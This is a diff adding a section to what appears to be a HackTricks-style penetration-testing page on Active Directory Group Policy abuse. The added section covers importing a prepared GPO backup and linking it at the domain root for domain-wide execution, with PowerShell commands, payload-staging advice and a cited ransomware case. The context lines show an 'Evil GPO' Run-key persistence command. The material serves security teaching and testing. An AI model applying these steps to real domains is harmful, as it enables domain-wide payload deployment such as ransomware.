@@ -247,6 +247,17 @@ New-GPO -Name "Evil GPO" | New-GPLink -Target "OU=Workstations,DC=dev,DC=domain,
 Set-GPPrefRegistryValue -Name "Evil GPO" -Context Computer -Action Create -Key "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" -ValueName "Updater" -Value "%COMSPEC% /b /c start /b /min \\dc-2\software\pivot.exe" -Type ExpandString
 ```
 
+### Import a prepared GPO backup for domain-wide execution
+
+When an operator already has a GPO backup containing a computer-side scheduled task, `Import-GPO` can load its **settings** into a target GPO, including a newly created one with `-CreateIfNeeded`; `New-GPLink` then applies that policy at the domain root.<sup>[[25]](#references)[[21]](#references)</sup> This differs from building each preference on the target with `New-GPOImmediateTask`. The operator needs rights to create/edit the GPO and link it to the domain.<sup>[[21]](#references)</sup> Stage any referenced executable separately at a UNC path readable by the target computers (for example, in SYSVOL); importing policy settings does **not** upload that executable.<sup>[[25]](#references)[[26]](#references)</sup> One observed deployment packaged a prepared GPO, a separate self-extracting payload, and the import/link script together.<sup>[[26]](#references)</sup>
+
+```powershell
+Import-GPO -BackupGpoName 'StagedPolicy' -Path 'C:\GPOBackup' -TargetName 'StagedPolicy' -CreateIfNeeded
+New-GPLink -Name 'StagedPolicy' -Target 'DC=example,DC=local'
+```
+
+If the backup contains source-domain UNC paths or security principals, use an `Import-GPO` migration table rather than assuming those references will work in the target domain.<sup>[[25]](#references)</sup> A link alone is not proof of execution: confirm the policy scope, computer-side task, payload path, and refresh on a test target. See [remote scheduled-task execution](../../lateral-movement/atexec.md) for a different, host-by-host method.
+
 ### SharpGPOAbuse - Abuse GPO
 
 SharpGPOAbuse offers a method to abuse existing GPOs by adding tasks or modifying settings without the need to create new GPOs. This tool requires modification of existing GPOs or using RSAT tools to create new ones before applying changes:
@@ -491,4 +502,6 @@ Notes:
 - [22] [GroupPolicyBackdoor](https://github.com/synacktiv/GroupPolicyBackdoor)
 - [23] [Get-ADDomainController - Microsoft Learn](https://learn.microsoft.com/en-us/powershell/module/activedirectory/get-addomaincontroller?view=windowsserver2025-ps)
 - [24] [Group Policy scope in Windows - Microsoft Learn](https://learn.microsoft.com/en-us/windows-server/identity/ad-ds/manage/group-policy/group-policy-scope)
+- [25] [Microsoft Learn - Import-GPO](https://learn.microsoft.com/en-us/powershell/module/grouppolicy/import-gpo?view=windowsserver2025-ps)
+- [26] [Securelist - Citrus ransomware](https://securelist.com/citrus-ransomware/121879)
 {{#include ../../../banners/hacktricks-training.md}}
